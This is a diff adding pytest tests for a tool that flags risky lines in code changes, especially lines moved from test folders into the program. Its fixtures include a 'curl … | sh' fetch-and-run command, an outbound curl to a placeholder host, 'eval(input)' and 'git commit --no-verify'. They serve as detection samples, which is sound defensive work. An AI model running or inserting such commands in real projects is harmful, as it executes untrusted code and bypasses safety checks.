@@ -8,7 +8,7 @@ import time
 
 import pytest
 from test_floor import run_dir, save
-from test_regions import commit_pair, draft, rule
+from test_regions import commit_pair, draft, git, rule
 from test_render import PLUGIN, ROOT, minimal, soup_of
 
 from code_manifest import doors
@@ -374,3 +374,128 @@ def test_a_use_of_the_network_says_when_its_line_holds_no_address(file, line, sa
 
 def test_no_line_of_the_network_claims_an_address_outside():
     assert doors.SENTENCES["net-out"] == "uses the network"
+
+
+def renamed(path, before: dict, after: dict) -> list[dict]:
+    """The rows for a change that also takes away every file the second version no longer has."""
+    git(path, "init", "-q")
+    git(path, "config", "core.autocrlf", "false")
+    commits = []
+    for files in (before, after):
+        for name in before.keys() - files.keys():
+            (path / name).unlink()
+        for name, content in files.items():
+            (path / name).parent.mkdir(parents=True, exist_ok=True)
+            (path / name).write_text(content, encoding="utf-8", newline="")
+        git(path, "add", "-A")
+        git(path, "commit", "-qm", "c", "--allow-empty")
+        commits.append(git(path, "rev-parse", "HEAD"))
+    base, head = commits
+    return doors.doors(str(path), base, head, inspect_range(str(path), base, head))["found"]
+
+
+PIPED = "curl -sS https://get.example.invalid/i.sh | sh\n"
+BODY = "echo one\necho two\necho three\n"
+
+
+@pytest.mark.parametrize(
+    ("was", "now", "line", "door"),
+    [
+        ("tests/setup.sh", "setup.sh", PIPED, "download-run"),
+        ("test/setup.sh", "scripts/setup.sh", PIPED, "download-run"),
+        ("fixtures/run.js", "src/run.js", "eval(input);\n", "runs-text"),
+        ("__tests__/run.js", "run.js", "eval(input);\n", "runs-text"),
+        ("tests/push.sh", "bin/push.sh", "git commit --no-verify\n", "check-off"),
+        ("tests/get.sh", "get.sh", "curl https://collect.example.invalid/x\n", "net-out"),
+    ],
+    ids=["tests", "test-folder", "fixtures", "dunder", "check", "network"],
+)
+def test_a_line_renamed_out_of_the_tests_is_new_for_the_program(tmp_path, was, now, line, door):
+    (row,) = renamed(tmp_path, {was: BODY + line}, {now: BODY + line})
+    assert (row["door"], row["move"]) == (door, "new")
+    assert row["says"].endswith("; the same stood in a test file before, and stands in the program now")
+    assert (row["citation"]["file"], row["citation"]["start_line"]) == (now, 4)
+    assert (row["before"]["file"], row["before"]["start_line"]) == (was, 4)
+    assert row["before"]["commit"] != row["citation"]["commit"]
+
+
+def test_a_line_the_tests_keep_is_still_new_for_the_program(tmp_path):
+    before = {"tests/setup.sh": PIPED, "a.sh": BODY}
+    (row,) = renamed(tmp_path, before, {**before, "a.sh": BODY + PIPED})
+    assert (row["move"], row["before"]["file"]) == ("new", "tests/setup.sh")
+
+
+def test_a_package_of_the_tests_is_new_for_the_program(tmp_path):
+    before = {"tests/requirements.txt": "left-pad==1\n", "requirements.txt": "six\n"}
+    (row,) = renamed(tmp_path, before, {**before, "requirements.txt": "six\nleft-pad==1\n"})
+    assert (row["door"], row["move"], row["before"]["file"]) == (
+        "new-package",
+        "new",
+        "tests/requirements.txt",
+    )
+
+
+@pytest.mark.parametrize("now", ["tests/setup.sh", "fixtures/setup.sh"])
+def test_a_line_renamed_into_the_tests_is_gone_from_the_program(tmp_path, now):
+    (row,) = renamed(tmp_path, {"setup.sh": BODY + PIPED}, {now: BODY + PIPED})
+    assert (row["door"], row["move"], row["citation"]["file"]) == ("download-run", "gone", "setup.sh")
+    assert "before" not in row
+
+
+@pytest.mark.parametrize(
+    ("before", "after"),
+    [
+        ({"tests/a.sh": BODY + PIPED}, {"tests/b.sh": BODY + PIPED}),
+        ({"tests/a.sh": BODY + PIPED}, {"tests/unit/a.sh": BODY + PIPED}),
+        ({"tests/a.sh": BODY + PIPED}, {"fixtures/a.sh": BODY + PIPED}),
+        ({"test/a.sh": BODY + PIPED}, {"tests/a.sh": BODY + PIPED}),
+        ({"a_test.go": BODY}, {"b_test.go": BODY}),
+        ({"test_a.py": "eval(x)\n"}, {"tests/a.py": "eval(x)\n"}),
+        ({"a.sh": BODY + PIPED}, {"b.sh": BODY + PIPED}),
+        ({"a.sh": BODY + PIPED}, {"scripts/a.sh": BODY + PIPED}),
+        ({"src/run.js": "eval(x);\n"}, {"lib/run.js": "eval(x);\n"}),
+        ({"tests/a.sh": BODY}, {"a.sh": BODY}),
+        ({"a.sh": BODY}, {"tests/a.sh": BODY}),
+        ({"tests/a.sh": BODY + PIPED, "p.sh": PIPED}, {"a.sh": BODY + PIPED, "p.sh": PIPED}),
+        (
+            {"tests/a.sh": BODY + PIPED, "p.sh": PIPED + BODY},
+            {"a.sh": BODY + PIPED, "p.sh": PIPED + BODY + "x\n"},
+        ),
+        ({"a.sh": BODY + PIPED, "tests/p.sh": PIPED}, {"b.sh": BODY + PIPED, "tests/p.sh": PIPED}),
+        ({"tests/notes.txt": PIPED}, {"notes.txt": PIPED}),
+    ],
+    ids=[
+        "test-name",
+        "test-deeper",
+        "test-to-fixtures",
+        "test-to-tests",
+        "go-tests",
+        "named-test",
+        "name",
+        "into-folder",
+        "folder-to-folder",
+        "harmless-out",
+        "harmless-in",
+        "program-has-it",
+        "changed-program-has-it",
+        "program-keeps-it",
+        "not-read",
+    ],
+)
+def test_an_honest_rename_is_quiet(tmp_path, before, after):
+    assert renamed(tmp_path, before, after) == []
+
+
+def test_the_box_shows_both_places_with_their_folders(tmp_path):
+    cited = {"start_line": 1, "end_line": 1, "commit": "a" * 40}
+    row = {
+        "door": "download-run",
+        "move": "new",
+        "says": "x",
+        "citation": {"file": "bin/a.sh", **cited},
+        "before": {"file": "tests/a.sh", **cited},
+    }
+    report = {**minimal(), "doors": {"found": [row], "more": 0, "lines_only": [], "too_large": []}}
+    item = soup_of(render(report)).select_one("#doors .dl li")
+    assert item.get_text("", strip=False).strip() == "new x bin/a.sh:1 before: tests/a.sh:1"
+    assert not item.select(".sr")
